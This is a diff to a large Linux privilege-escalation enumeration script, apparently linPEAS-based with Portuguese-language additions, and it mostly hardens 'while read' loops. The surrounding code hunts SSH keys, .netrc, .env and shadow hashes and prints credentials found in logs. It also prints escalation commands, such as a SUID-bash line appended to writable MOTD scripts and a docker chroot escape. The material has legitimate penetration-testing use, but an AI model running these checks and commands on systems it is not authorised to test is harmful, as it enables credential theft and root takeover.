@@ -22933,7 +22933,7 @@ printf "%s\n" "$sgids_files" | while IFS= read -r sfile; do
         printf $ITALIC
         if ! [ "$FAST" ]; then
           if [ "$STRINGS" ]; then
-            $STRINGS "$sname" | sort | uniq | while read sline; do
+            $STRINGS "$sname" | sort | uniq | while IFS= read -r sline; do
               sline_first="$(echo $sline | cut -d ' ' -f1)"
               if echo "$sline_first" | grep -qEv "$cfuncs"; then
                 if echo "$sline_first" | grep -q "/" && [ -f "$sline_first" ]; then #If a path
@@ -23078,7 +23078,7 @@ if ! [ "$SEARCH_IN_FOLDER" ]; then
   echo "Files with capabilities (limited to 50):"
   binfmt_probe_count=0
   cap_inventory_count=0
-  getcap -r / 2>/dev/null | head -n 51 | while read cb; do
+  getcap -r / 2>/dev/null | head -n 51 | while IFS= read -r cb; do
     cap_inventory_count=$((cap_inventory_count + 1))
     if [ "$cap_inventory_count" -gt 50 ]; then
       echo "Capability inventory is partial: more than 50 files have capabilities."
@@ -23220,7 +23220,7 @@ if ! [ "$SEARCH_IN_FOLDER" ] && ! [ "$IAMROOT" ]; then
     printf $ITALIC$GREEN"/etc/ld.so.preload\n"$NC;
   fi
   cat /etc/ld.so.preload 2>/dev/null | sed -${E} "s,$Wfolders,${SED_RED_YELLOW},g"
-  cat /etc/ld.so.preload 2>/dev/null | while read l; do
+  cat /etc/ld.so.preload 2>/dev/null | while IFS= read -r l; do
     if [ -f "$l" ] && [ -w "$l" ]; then echo "You have write privileges over $l" | sed -${E} "s,.*,${SED_RED_YELLOW},"; fi
   done
 fi
@@ -23325,10 +23325,10 @@ apparmor_crackarmor_review() (
 if ! [ "$SEARCH_IN_FOLDER" ]; then
   if [ -d "/etc/apparmor.d/" ] && [ -r "/etc/apparmor.d/" ]; then
     print_2title "AppArmor binary profiles" "T1518.001"
-    ls -l /etc/apparmor.d/ 2>/dev/null | grep -E "^-" | grep "\."
+    ls -l /etc/apparmor.d/ 2>/dev/null | grep -E "^-.*\."
     echo ""
   fi
-  if [ "$(uname -s 2>/dev/null)" = Linux ] &&
+  if [ "${_UNAME_S}" = "Linux" ] &&
      grep -Eq '^ID=("ubuntu"|ubuntu)$' /etc/os-release 2>/dev/null &&
      command -v dpkg-query >/dev/null 2>&1; then
     apparmor_ca_release=$(sed -n 's/^VERSION_ID="\{0,1\}\([0-9][0-9.]*\)"\{0,1\}$/\1/p' /etc/os-release 2>/dev/null | head -n 1)
@@ -23400,7 +23400,7 @@ fi
 if check_mitre_filter "T1083"; then
 if ! [ "$IAMROOT" ]; then
   print_2title "Searching folders owned by me containing others files on it (limit 100)" "T1083"
-  (find "$ROOT_FOLDER" -type d -user "$USER" ! -path "/proc/*" ! -path "/sys/*" 2>/dev/null | head -n 100 | while read d; do find "$d" -maxdepth 1 ! -user "$USER" \( -type f -or -type d \) -exec ls -l {} \; 2>/dev/null; done) | sort | uniq | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN},g" | sed -${E} "s,$nosh_usrs,${SED_BLUE},g" | sed -${E} "s,$knw_usrs,${SED_GREEN},g" | sed "s,$USER,${SED_LIGHT_MAGENTA},g" | sed "s,root,${C}[1;13m&${C}[0m,g"
+  (find "$ROOT_FOLDER" -type d -user "$USER" ! -path "/proc/*" ! -path "/sys/*" 2>/dev/null | head -n 100 | while IFS= read -r d; do find "$d" -maxdepth 1 ! -user "$USER" \( -type f -or -type d \) -exec ls -l {} \; 2>/dev/null; done) | sort | uniq | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN},g" | sed -${E} "s,$nosh_usrs,${SED_BLUE},g" | sed -${E} "s,$knw_usrs,${SED_GREEN},g" | sed "s,$USER,${SED_LIGHT_MAGENTA},g" | sed "s,root,${C}[1;13m&${C}[0m,g"
   echo ""
 fi
 
@@ -23409,7 +23409,7 @@ fi
 if check_mitre_filter "T1083"; then
 if ! [ "$IAMROOT" ]; then
   print_2title "Readable files belonging to root and readable by me but not world readable" "T1083"
-  (find "$ROOT_FOLDER" -type f -user root ! -perm -o=r ! -path "/proc/*" 2>/dev/null | grep -v "\.journal" | while read f; do if [ -r "$f" ]; then ls -l "$f" 2>/dev/null | sed -${E} "s,/.*,${SED_RED},"; fi; done) || echo_not_found
+  (find "$ROOT_FOLDER" -type f -user root ! -perm -o=r ! -path "/proc/*" 2>/dev/null | grep -v "\.journal" | while IFS= read -r f; do if [ -r "$f" ]; then ls -l "$f" 2>/dev/null | sed -${E} "s,/.*,${SED_RED},"; fi; done) || echo_not_found
   echo ""
 fi
 
@@ -23430,7 +23430,7 @@ if ! [ "$IAMROOT" ]; then
     '(' '(' -type f -o -type d ')' '(' -user "$USER" -o -perm -o=w ')' \
       ! -path "/proc/*" ! -path "/sys/*" ! -path "/dev/*" ! -path "/snap/*" ! -path "$HOME/*" -print ')' \
     2>/dev/null | grep -Ev "$notExtensions" | sort | uniq | awk -F/ '{line_init=$0; if (!cont){ cont=0 }; $NF=""; act=$0; if (act == pre){(cont += 1)} else {cont=0}; if (cont < 5){ print line_init; } if (cont == "5"){print "#)You_can_write_even_more_files_inside_last_directory\n"}; pre=act }' | head -n 200)
-  printf "%s\n" "$obmowbe" | while read l; do
+  printf "%s\n" "$obmowbe" | while IFS= read -r l; do
     if echo "$l" | grep -q "You_can_write_even_more_files_inside_last_directory"; then printf $ITALIC"$l\n"$NC;
     elif echo "$l" | grep -qE "$writeVB"; then
       echo "$l" | sed -${E} "s,$writeVB,${SED_RED_YELLOW},"
@@ -23457,7 +23457,7 @@ if ! [ "$IAMROOT" ]; then
       2>/dev/null | grep -Ev "$notExtensions" | awk -F/ '{line_init=$0; if (!cont){ cont=0 }; $NF=""; act=$0; if (act == pre){(cont += 1)} else {cont=0}; if (cont < 5){ print line_init; } if (cont == "5"){print "#)You_can_write_even_more_files_inside_last_directory\n"}; pre=act }' | head -n 200)
     if [ "$iwfbg" ] || [ "$DEBUG" ]; then
       printf "  Group $GREEN$g:\n$NC";
-      printf "%s\n" "$iwfbg" | while read l; do
+      printf "%s\n" "$iwfbg" | while IFS= read -r l; do
         if echo "$l" | grep -q "You_can_write_even_more_files_inside_last_directory"; then printf $ITALIC"$l\n"$NC;
         elif echo "$l" | grep -Eq "$writeVB"; then
           echo "$l" | sed -${E} "s,$writeVB,${SED_RED_YELLOW},"
@@ -23576,7 +23576,7 @@ if check_mitre_filter "T1574.007"; then
 if ! [ "$SEARCH_IN_FOLDER" ]; then
   print_2title ".sh files in path" "T1574.007"
   print_info "https://book.hacktricks.wiki/en/linux-hardening/processes-crontab-systemd-dbus/process-enumeration-and-service-paths.html#follow-the-service-execution-chain"
-  echo $PATH | tr ":" "\n" | while read d; do
+  echo $PATH | tr ":" "\n" | while IFS= read -r d; do
     find "$d" \( -name "*.sh" -o -name "*.sh.*" \) 2>/dev/null | while IFS= read -r f; do
       if ! [ "$IAMROOT" ] && [ -O "$f" ]; then
         echo "You own the script: $f" | sed -${E} "s,.*,${SED_RED},"
@@ -23591,7 +23591,7 @@ if ! [ "$SEARCH_IN_FOLDER" ]; then
   broken_links=$(find "$d" -type l 2>/dev/null | xargs file 2>/dev/null | grep broken)
   if [ "$broken_links" ] || [ "$DEBUG" ]; then 
     print_2title "Broken links in path" "T1574.007"
-    echo $PATH | tr ":" "\n" | while read d; do
+    echo $PATH | tr ":" "\n" | while IFS= read -r d; do
       find "$d" -type l 2>/dev/null | xargs file 2>/dev/null | grep broken | sed -${E} "s,broken,${SED_RED},";
     done
     echo ""
@@ -23673,7 +23673,7 @@ print_2title "Writable log files (logrotten) (limit 50)" "T1070.002"
   logrotate --version 2>/dev/null || echo_not_found "logrotate"
   lastWlogFolder="ImPOsSiBleeElastWlogFolder"
   logfind=$(find "$ROOT_FOLDER" -type f -name "*.log" -o -name "*.log.*" 2>/dev/null | awk -F/ '{line_init=$0; if (!cont){ cont=0 }; $NF=""; act=$0; if (act == pre){(cont += 1)} else {cont=0}; if (cont < 3){ print line_init; }; if (cont == "3"){print "#)You_can_write_more_log_files_inside_last_directory"}; pre=act}' | head -n 50)
-  printf "%s\n" "$logfind" | while read log; do
+  printf "%s\n" "$logfind" | while IFS= read -r log; do
     if ! [ "$IAMROOT" ] && [ "$log" ] && [ -w "$log" ] || ! [ "$IAMROOT" ] && echo "$log" | grep -qE "$Wfolders"; then #Only print info if something interesting found
       if echo "$log" | grep -q "You_can_write_more_log_files_inside_last_directory"; then printf $ITALIC"$log\n"$NC;
       elif ! [ "$IAMROOT" ] && [ -w "$log" ] && [ "$(command -v logrotate 2>/dev/null)" ] && logrotate --version 2>&1 | grep -qE ' 1| 2| 3.1'; then printf "Writable:$RED $log\n"$NC; #Check vuln version of logrotate is used and print red in that case
@@ -23881,7 +23881,7 @@ fi
 if check_mitre_filter "T1552.001"; then
 print_2title "Backup files (limited 100)" "T1552.001"
 backs=$(find "$ROOT_FOLDER" -type f \( -name "*backup*" -o -name "*\.bak" -o -name "*\.bak\.*" -o -name "*\.bck" -o -name "*\.bck\.*" -o -name "*\.bk" -o -name "*\.bk\.*" -o -name "*\.old" -o -name "*\.old\.*" \) -not -path "/proc/*" 2>/dev/null)
-printf "%s\n" "$backs" | head -n 100 | while read b ; do
+printf "%s\n" "$backs" | head -n 100 | while IFS= read -r b ; do
   if [ -r "$b" ]; then
     ls -l "$b" | grep -Ev "$notBackup" | grep -Ev "$notExtensions" | sed -${E} "s,backup|bck|\.bak|\.old,${SED_RED},g";
   fi;
@@ -24225,7 +24225,7 @@ if check_mitre_filter "T1552.001"; then
 if ! [ "$SEARCH_IN_FOLDER" ]; then
   print_2title "Readable files inside /tmp, /var/tmp, /private/tmp, /private/var/at/tmp, /private/var/tmp, and backup folders (limit 70)" "T1552.001"
   filstmpback=$(find /tmp /var/tmp /private/tmp /private/var/at/tmp /private/var/tmp $backup_folders_row -type f 2>/dev/null | grep -Ev "dpkg\.statoverride\.|dpkg\.status\.|apt\.extended_states\.|dpkg\.diversions\." | head -n 70)
-  printf "%s\n" "$filstmpback" | while read f; do if [ -r "$f" ]; then ls -l "$f" 2>/dev/null; fi; done
+  printf "%s\n" "$filstmpback" | while IFS= read -r f; do if [ -r "$f" ]; then ls -l "$f" 2>/dev/null; fi; done
   echo ""
 fi
 
@@ -24243,7 +24243,7 @@ fi
 if check_mitre_filter "T1552.001"; then
 if [ "$PSTORAGE_HISTORY" ] || [ "$DEBUG" ]; then
   print_2title "Searching passwords in history files" "T1552.001"
-  printf "%s\n" "$PSTORAGE_HISTORY" | while read f; do grep -EiH "$pwd_inside_history" "$f" 2>/dev/null | sed -${E} "s,$pwd_inside_history,${SED_RED},"; done
+  printf "%s\n" "$PSTORAGE_HISTORY" | while IFS= read -r f; do grep -EiH "$pwd_inside_history" "$f" 2>/dev/null | sed -${E} "s,$pwd_inside_history,${SED_RED},"; done
   echo ""
 fi
 
@@ -24788,7 +24788,7 @@ fi
 
 # ── Kernel CVEs ─────────────────────────────────────────
 print_2title "Kernel CVEs (Dirty Pipe, GameOver(lay), Looney Tunables, nftables)"
-KVER=${_UNAME_R:-$(uname -r 2>/dev/null)}
+KVER=${_UNAME_R:-${_UNAME_R:-$(uname -r 2>/dev/null)}}
 extra_info "Kernel: $KVER"
 
 # CVE-2022-0847 afeta 5.8.0 ate 5.10.101, 5.15.0-5.15.24, 5.16.0-5.16.10 (fix: 5.10.102, 5.15.25, 5.16.11)
@@ -24899,10 +24899,10 @@ fi
 # ── Systemd Timers ──────────────────────────────────────
 print_2title "Systemd Timers -- Alternativa Oculta ao Cron"
 systemctl list-timers --all 2>/dev/null | grep -v "^NEXT\|^$\|listed"
-find /etc/systemd /usr/lib/systemd /run/systemd -name "*.timer" -o -name "*.service" 2>/dev/null | while read f; do
+find /etc/systemd /usr/lib/systemd /run/systemd -name "*.timer" -o -name "*.service" 2>/dev/null | while IFS= read -r f; do
   [ -w "$f" ] && extra_hit "Timer/Service gravavel: $f"
 done
-find /etc/systemd /usr/lib/systemd -type d -writable 2>/dev/null | while read d; do
+find /etc/systemd /usr/lib/systemd -type d -writable 2>/dev/null | while IFS= read -r d; do
   extra_hit "Diretorio systemd gravavel: $d"
 done
 
@@ -24916,12 +24916,12 @@ fi
 # ── Snap / Flatpak ───────────────────────────────────────
 print_2title "Snap / Flatpak sem Sandbox Adequada"
 if command -v snap >/dev/null 2>&1; then
-  snap list 2>/dev/null | grep "classic" | while read line; do
+  snap list 2>/dev/null | grep "classic" | while IFS= read -r line; do
     extra_hit "Snap classico (sem sandbox): $line"
   done
 fi
 if command -v flatpak >/dev/null 2>&1; then
-  flatpak list --app -q 2>/dev/null | while read app; do
+  flatpak list --app -q 2>/dev/null | while IFS= read -r app; do
     flatpak info --show-permissions "$app" 2>/dev/null | grep -q "filesystem=host" && \
       extra_hit "Flatpak com filesystem=host: $app"
   done
@@ -24995,7 +24995,7 @@ if [ -S "/run/containerd/containerd.sock" ]; then
   ls -la /run/containerd/containerd.sock
 fi
 
-find /sys/fs/cgroup -name "release_agent" -writable 2>/dev/null | while read ra; do
+find /sys/fs/cgroup -name "release_agent" -writable 2>/dev/null | while IFS= read -r ra; do
   extra_hit "cgroups release_agent gravavel -- container escape possivel: $ra"
 done
 
@@ -25034,13 +25034,13 @@ for f in /etc/mysql/my.cnf /var/www/*/wp-config.php /var/www/*/.env /opt/*/.env 
 done
 
 extra_info "Arquivos .env no sistema:"
-timeout 30 find / -maxdepth 10 -name ".env" -not -path "*/proc/*" -not -path "*/sys/*" -not -path "*node_modules*" 2>/dev/null | while read f; do
+timeout 30 find / -maxdepth 10 -name ".env" -not -path "*/proc/*" -not -path "*/sys/*" -not -path "*node_modules*" 2>/dev/null | while IFS= read -r f; do
   [ -r "$f" ] && extra_hit ".env: $f" && grep -v "^#\|^$" "$f" 2>/dev/null | head -5
 done
 
 # ── PATH Hijacking ───────────────────────────────────────
 print_2title "PATH Hijacking e LD_PRELOAD"
-echo "$PATH" | tr ':' '\n' | while read dir; do
+echo "$PATH" | tr ':' '\n' | while IFS= read -r dir; do
   [ -w "$dir" ] 2>/dev/null && extra_hit "Diretorio gravavel no PATH: $dir"
 done
 
@@ -25048,13 +25048,13 @@ if [ -f "/etc/ld.so.preload" ]; then
   extra_hit "/etc/ld.so.preload existe:"
   cat /etc/ld.so.preload
 fi
-find /etc/ld.so.conf.d/ -writable 2>/dev/null | while read f; do
+find /etc/ld.so.conf.d/ -writable 2>/dev/null | while IFS= read -r f; do
   extra_hit "ld.so.conf.d gravavel: $f"
 done
 
 # ── LD_PRELOAD em arquivos systemd .service ──────────────
 print_2title "LD_PRELOAD em Servicos Systemd"
-find /etc/systemd /usr/lib/systemd /run/systemd -name "*.service" 2>/dev/null | while read svc; do
+find /etc/systemd /usr/lib/systemd /run/systemd -name "*.service" 2>/dev/null | while IFS= read -r svc; do
   ld_line=$(grep -iE "^Environment.*LD_PRELOAD|^EnvironmentFile.*=" "$svc" 2>/dev/null | head -1)
   if [ -n "$ld_line" ]; then
     lib_path=$(echo "$ld_line" | grep -oE "LD_PRELOAD=[^ ]+" | cut -d= -f2 | tr -d '"'"'" )
@@ -25077,7 +25077,7 @@ if command -v at >/dev/null 2>&1 || [ -d /var/spool/at ]; then
     extra_hit "/var/spool/at e gravavel -- possivel persistencia via job at"
     add_score 7 "/var/spool/at gravavel"
   fi
-  find /var/spool/at -type f 2>/dev/null | while read f; do
+  find /var/spool/at -type f 2>/dev/null | while IFS= read -r f; do
     extra_warn "Job at encontrado: $f"
     [ -r "$f" ] && head -5 "$f"
   done
@@ -25097,7 +25097,7 @@ fi
 # ── /etc/update-motd.d/ scripts graváveis (executam como root no login) ──
 print_2title "/etc/update-motd.d/ Graváveis (executa como root no SSH login)"
 if [ -d /etc/update-motd.d ]; then
-  find /etc/update-motd.d/ -type f -writable 2>/dev/null | while read f; do
+  find /etc/update-motd.d/ -type f -writable 2>/dev/null | while IFS= read -r f; do
     extra_hit "MOTD script gravavel (executa como root no login): $f"
     add_score 9 "motd script gravavel: $f"
     add_exploit "echo 'cp /bin/bash /tmp/bash_suid; chmod +s /tmp/bash_suid' >> $f  # executa no proximo SSH login"
@@ -25106,7 +25106,7 @@ fi
 
 # ── Timers systemd com ExecStart gravável ─────────────────
 print_2title "Systemd Timers com ExecStart Gravavel"
-find /etc/systemd /usr/lib/systemd /run/systemd -name "*.timer" 2>/dev/null | while read timer; do
+find /etc/systemd /usr/lib/systemd /run/systemd -name "*.timer" 2>/dev/null | while IFS= read -r timer; do
   service=$(echo "$timer" | sed 's/\.timer$/.service/')
   [ -f "$service" ] || service=$(grep -m1 "^Unit=" "$timer" 2>/dev/null | cut -d= -f2)
   [ -f "$service" ] || continue
@@ -25139,7 +25139,7 @@ done
 
 # ── Pacotes de Linguagem Gravável ────────────────────────
 print_2title "PATH Hijacking via Pacotes (Python / Node / Ruby / Perl)"
-python3 -c "import site; print('\n'.join(site.getsitepackages()))" 2>/dev/null | while read d; do
+python3 -c "import site; print('\n'.join(site.getsitepackages()))" 2>/dev/null | while IFS= read -r d; do
   [ -w "$d" ] && extra_hit "Python site-packages gravavel: $d"
 done
 
@@ -25147,11 +25147,11 @@ for d in /usr/lib/node_modules /usr/local/lib/node_modules /usr/share/nodejs; do
   [ -d "$d" ] && [ -w "$d" ] && extra_hit "Node modules gravavel: $d"
 done
 
-find /var/lib/gems /usr/local/lib/ruby /usr/lib/ruby -writable -maxdepth 4 2>/dev/null | while read d; do
+find /var/lib/gems /usr/local/lib/ruby /usr/lib/ruby -writable -maxdepth 4 2>/dev/null | while IFS= read -r d; do
   extra_hit "Ruby gems gravavel: $d"
 done
 
-perl -e 'print join("\n", @INC)' 2>/dev/null | while read d; do
+perl -e 'print join("\n", @INC)' 2>/dev/null | while IFS= read -r d; do
   [ -w "$d" ] 2>/dev/null && extra_hit "Perl lib gravavel: $d"
 done
 
@@ -25161,7 +25161,7 @@ print_2title "Capabilities Avancadas e Processos com Caps Ativas"
 _GETCAP_CACHE=$(mktemp /tmp/.lpe_getcap_XXXXXX 2>/dev/null || echo "/tmp/.lpe_getcap_$$")
 timeout 60 getcap -r / 2>/dev/null > "$_GETCAP_CACHE"
 grep -E "cap_sys_admin|cap_net_raw|cap_dac_override|cap_setuid|cap_sys_ptrace|cap_sys_module|cap_net_admin" \
-  "$_GETCAP_CACHE" | while read line; do extra_hit "CAPABILITY PERIGOSA: $line"; done
+  "$_GETCAP_CACHE" | while IFS= read -r line; do extra_hit "CAPABILITY PERIGOSA: $line"; done
 
 for _pid_dir in /proc/[0-9]*/; do
   pid=${_pid_dir#/proc/}; pid=${pid%/}
@@ -25184,14 +25184,14 @@ mount 2>/dev/null | grep nfs
 # ── Cron Avançado ────────────────────────────────────────
 print_2title "Cron -- Scripts Chamados Graváveis"
 grep -hE "^[^#].*/" /etc/cron* /var/spool/cron/crontabs/* 2>/dev/null | \
-  grep -oE "/[a-zA-Z0-9/_.-]+" | sort -u | while read script; do
+  grep -oE "/[a-zA-Z0-9/_.-]+" | sort -u | while IFS= read -r script; do
   [ -f "$script" ] && [ -w "$script" ] && extra_hit "Script cron gravavel: $script"
 done
 
 # ── SUID Incomum ─────────────────────────────────────────
 print_2title "SUID/SGID Nao-Padrao"
 COMMON_SUID="sudo|su|passwd|ping|ping6|mount|umount|fusermount|newgrp|gpasswd|chsh|chfn|at|crontab|pkexec"
-find / -perm -4000 -type f 2>/dev/null | grep -vE "$COMMON_SUID" | while read f; do
+find / -perm -4000 -type f 2>/dev/null | grep -vE "$COMMON_SUID" | while IFS= read -r f; do
   extra_hit "SUID incomum: $f"; ls -la "$f"
 done
 
@@ -25205,7 +25205,7 @@ done
 id | grep -q docker && extra_hit "Voce esta no grupo docker -- escalada: docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
 id | grep -q lxd    && extra_hit "Voce esta no grupo lxd -- escalada para root via container LXD"
 
-awk -F: '($3==0){print $1}' /etc/passwd | grep -v "^root$" | while read u; do
+awk -F: '($3==0){print $1}' /etc/passwd | grep -v "^root$" | while IFS= read -r u; do
   extra_hit "UID 0 extra (alem do root): $u"
 done
 
@@ -25513,7 +25513,7 @@ if [ "$EXTRA_PSMON" = "1" ]; then
   SNAP1_FILE=$(mktemp /tmp/.lpe_snap_XXXXXX)
   echo "$SNAP1" > "$SNAP1_FILE"
   (echo "$SNAP2"; echo "$SNAP3") | grep -vFf "$SNAP1_FILE" | \
-    grep -iE "^[0-9]+ +root" | while read line; do
+    grep -iE "^[0-9]+ +root" | while IFS= read -r line; do
     extra_hit "Novo processo root detectado: $line"
   done
   rm -f "$SNAP1_FILE"
@@ -25585,7 +25585,7 @@ fi
 print_2title "SSH Keys Privadas e Agent Forwarding"
 extra_info "Chaves SSH privadas encontradas:"
 find /home /root /etc/ssh /tmp /var/tmp -name "id_rsa" -o -name "id_ed25519" \
-  -o -name "id_ecdsa" -o -name "id_dsa" -o -name "*.pem" 2>/dev/null | while read k; do
+  -o -name "id_ecdsa" -o -name "id_dsa" -o -name "*.pem" 2>/dev/null | while IFS= read -r k; do
   if [ -r "$k" ]; then
     if grep -q "ENCRYPTED" "$k" 2>/dev/null; then
       extra_warn "Chave SSH (com passphrase): $k"
@@ -25597,7 +25597,7 @@ find /home /root /etc/ssh /tmp /var/tmp -name "id_rsa" -o -name "id_ed25519" \
 done
 
 extra_info "SSH agent sockets expostos:"
-find /tmp /run -name "agent.*" -o -name "ssh-*" 2>/dev/null | while read s; do
+find /tmp /run -name "agent.*" -o -name "ssh-*" 2>/dev/null | while IFS= read -r s; do
   [ -S "$s" ] && extra_hit "SSH agent socket: $s ($(ls -la "$s"))"
 done
 
@@ -25607,7 +25607,7 @@ if [ -n "$SSH_AUTH_SOCK" ]; then
 fi
 
 extra_info "authorized_keys dos usuarios:"
-find /home /root -name "authorized_keys" 2>/dev/null | while read f; do
+find /home /root -name "authorized_keys" 2>/dev/null | while IFS= read -r f; do
   [ -r "$f" ] && extra_warn "$f:" && cat "$f" | head -3
 done
 
@@ -25638,7 +25638,7 @@ done
 
 # ── .netrc ───────────────────────────────────────────────
 extra_info "Arquivos .netrc com credenciais FTP/HTTP:"
-find /home /root -name ".netrc" 2>/dev/null | while read f; do
+find /home /root -name ".netrc" 2>/dev/null | while IFS= read -r f; do
   [ -r "$f" ] && extra_hit ".netrc: $f" && cat "$f"
 done
 
@@ -25749,12 +25749,12 @@ fi
 [ "$_se_vuln" -eq 1 ] && extra_hit "CVE-2023-22809 sudoedit bypass -- sudo $_se_ver < 1.9.12p2"
 
 extra_info "Binarios no sudo que sao graváveis:"
-sudo -l 2>/dev/null | grep -oE "/[a-zA-Z0-9/_.-]+" | while read bin; do
+sudo -l 2>/dev/null | grep -oE "/[a-zA-Z0-9/_.-]+" | while IFS= read -r bin; do
   [ -f "$bin" ] && [ -w "$bin" ] && extra_hit "Binario no sudo E gravavel: $bin"
 done
 
 extra_info "Scripts no sudo com diretorio pai gravavel:"
-sudo -l 2>/dev/null | grep -oE "/[a-zA-Z0-9/_.-]+" | while read bin; do
+sudo -l 2>/dev/null | grep -oE "/[a-zA-Z0-9/_.-]+" | while IFS= read -r bin; do
   dir=$(dirname "$bin")
   [ -w "$dir" ] 2>/dev/null && extra_hit "Diretorio do binario sudo gravavel: $dir ($bin)"
 done
@@ -25763,7 +25763,7 @@ done
 print_2title "Hashes Fracos em /etc/shadow"
 if [ -r "/etc/shadow" ]; then
   extra_info "Hashes por algoritmo:"
-  grep -v "^#\|^$\|:\*:\|:!:" /etc/shadow | awk -F: '{print $1, $2}' | while read user hash; do
+  grep -v "^#\|^$\|:\*:\|:!:" /etc/shadow | awk -F: '{print $1, $2}' | while IFS= read -r user hash; do
     case "$hash" in
       \$1\$*)  extra_hit "MD5 (quebr. rapido) -- $user: $hash" ;;
       \$2*\$*) extra_warn "bcrypt -- $user (lento)" ;;
@@ -25784,13 +25784,13 @@ fi
 print_2title "ACLs Permissivas e Atributos (lsattr)"
 extra_info "ACLs em arquivos criticos:"
 for f in /etc/passwd /etc/shadow /etc/sudoers /etc/crontab /root/.ssh/authorized_keys; do
-  getfacl "$f" 2>/dev/null | grep -v "^#\|^$" | grep -v "::---\|::r\|::rw" | while read acl; do
+  getfacl "$f" 2>/dev/null | grep -v "^#\|^$" | grep -v "::---\|::r\|::rw" | while IFS= read -r acl; do
     extra_hit "ACL incomum em $f: $acl"
   done
 done
 
 extra_info "Atributos especiais em /etc/ (lsattr):"
-lsattr /etc/*.conf /etc/passwd /etc/shadow /etc/sudoers 2>/dev/null | grep -v "^----" | while read line; do
+lsattr /etc/*.conf /etc/passwd /etc/shadow /etc/sudoers 2>/dev/null | grep -v "^----" | while IFS= read -r line; do
   extra_warn "Atributo especial: $line"
 done
 
@@ -25802,7 +25802,7 @@ extra_info "Segmentos de memoria legíveis por todos:"
 # Fix: verificar corretamente permissao world-readable (ultimo octeto >= 4)
 ipcs -m 2>/dev/null | awk 'NR>2 && length($4)>=3 {
   perm=$4+0; world=perm%8; if(world>=4) print $0
-}' | while read line; do
+}' | while IFS= read -r line; do
   extra_warn "Shared memory world-readable: $line"
 done
 
@@ -25811,7 +25811,7 @@ CORE=$(cat /proc/sys/kernel/core_pattern 2>/dev/null)
 ULIMIT=$(ulimit -c 2>/dev/null)
 if [ "$ULIMIT" != "0" ] && [ -n "$ULIMIT" ]; then
   extra_warn "Core dumps habilitados (ulimit -c = $ULIMIT) -- pattern: $CORE"
-  timeout 20 find / -maxdepth 8 \( -name "core" -o -name "core.[0-9]*" \) 2>/dev/null | head -5 | while read c; do
+  timeout 20 find / -maxdepth 8 \( -name "core" -o -name "core.[0-9]*" \) 2>/dev/null | head -5 | while IFS= read -r c; do
     extra_hit "Core dump encontrado: $c"
     strings "$c" 2>/dev/null | grep -iE "pass|token|secret|key" | head -5
   done
@@ -25833,32 +25833,32 @@ at -l 2>/dev/null
 
 extra_info "Jobs anacron:"
 [ -f /etc/anacrontab ] && cat /etc/anacrontab | grep -v "^#\|^$"
-find /var/spool/anacron -type f 2>/dev/null | while read f; do
+find /var/spool/anacron -type f 2>/dev/null | while IFS= read -r f; do
   extra_warn "Anacron spool: $f -- $(cat "$f" 2>/dev/null)"
 done
 
 # ── Logs com Credenciais ─────────────────────────────────
 print_2title "Logs com Credenciais em Texto Claro"
 extra_info "auth.log com senhas em comandos:"
-find /var/log -name "auth.log*" -o -name "secure*" 2>/dev/null | while read f; do
+find /var/log -name "auth.log*" -o -name "secure*" 2>/dev/null | while IFS= read -r f; do
   [ -r "$f" ] && grep -iE "pass|password" "$f" 2>/dev/null | \
-    grep -v "Failed\|Invalid\|PAM\|authentication failure" | tail -5 | while read line; do
+    grep -v "Failed\|Invalid\|PAM\|authentication failure" | tail -5 | while IFS= read -r line; do
     extra_hit "Log $f: $line"
   done
 done
 
 extra_info "Apache/Nginx logs com credenciais na URL:"
-find /var/log -name "access.log*" 2>/dev/null | while read f; do
-  [ -r "$f" ] && grep -iE "pass=|password=|token=|api_key=" "$f" 2>/dev/null | tail -5 | while read line; do
+find /var/log -name "access.log*" 2>/dev/null | while IFS= read -r f; do
+  [ -r "$f" ] && grep -iE "pass=|password=|token=|api_key=" "$f" 2>/dev/null | tail -5 | while IFS= read -r line; do
     extra_hit "Web log $f: $line"
   done
 done
 
 extra_info "Logs de app com tokens/stack traces:"
 find /var/log /opt /srv /app -name "*.log" 2>/dev/null | grep -v "^/var/log/syslog\|journal" | \
-  head -20 | while read f; do
+  head -20 | while IFS= read -r f; do
   [ -r "$f" ] && grep -iE "token|secret|api.key|password|credential" "$f" 2>/dev/null | \
-    grep -v "^#" | tail -3 | while read line; do
+    grep -v "^#" | tail -3 | while IFS= read -r line; do
     extra_hit "App log $f: $line"
   done
 done
@@ -25874,7 +25874,7 @@ case "$BPF" in
 esac
 
 extra_info "CAP_BPF em binarios:"
-grep "cap_bpf" "$_GETCAP_CACHE" 2>/dev/null | while read line; do
+grep "cap_bpf" "$_GETCAP_CACHE" 2>/dev/null | while IFS= read -r line; do
   extra_hit "CAP_BPF: $line"
 done
 
@@ -25901,10 +25901,10 @@ for dir in /etc/ansible /opt/ansible /home/*/.ansible /root/.ansible; do
   [ -d "$dir" ] || continue
   extra_warn "Diretorio Ansible: $dir"
   grep -rh "ansible_pass\|ansible_ssh_pass\|vault_password\|become_pass" "$dir" 2>/dev/null | \
-    grep -v "^#" | head -5 | while read line; do
+    grep -v "^#" | head -5 | while IFS= read -r line; do
     extra_hit "Credencial Ansible: $line"
   done
-  find "$dir" -name "*.vault" -o -name "vault.yml" -o -name "*secret*" 2>/dev/null | while read f; do
+  find "$dir" -name "*.vault" -o -name "vault.yml" -o -name "*secret*" 2>/dev/null | while IFS= read -r f; do
     extra_warn "Vault/secret: $f"
   done
 done
@@ -25912,7 +25912,7 @@ done
 for dir in /etc/puppet /opt/puppet /etc/puppetlabs; do
   [ -d "$dir" ] || continue
   extra_warn "Diretorio Puppet: $dir"
-  find "$dir" -name "*.pp" 2>/dev/null | xargs grep -l "password\|secret" 2>/dev/null | head -5 | while read f; do
+  find "$dir" -name "*.pp" 2>/dev/null | xargs grep -l "password\|secret" 2>/dev/null | head -5 | while IFS= read -r f; do
     extra_hit "Manifesto Puppet com credencial: $f"
     grep -iE "password|secret" "$f" 2>/dev/null | grep -v "^#" | head -3
   done
@@ -25921,7 +25921,7 @@ done
 for dir in /etc/chef /opt/chef /var/chef; do
   [ -d "$dir" ] || continue
   extra_warn "Diretorio Chef: $dir"
-  find "$dir" -name "*.pem" -o -name "client.rb" -o -name "knife.rb" 2>/dev/null | while read f; do
+  find "$dir" -name "*.pem" -o -name "client.rb" -o -name "knife.rb" 2>/dev/null | while IFS= read -r f; do
     extra_hit "Chef credential/key: $f"
     [ -r "$f" ] && cat "$f" 2>/dev/null | grep -v "^#" | head -5
   done
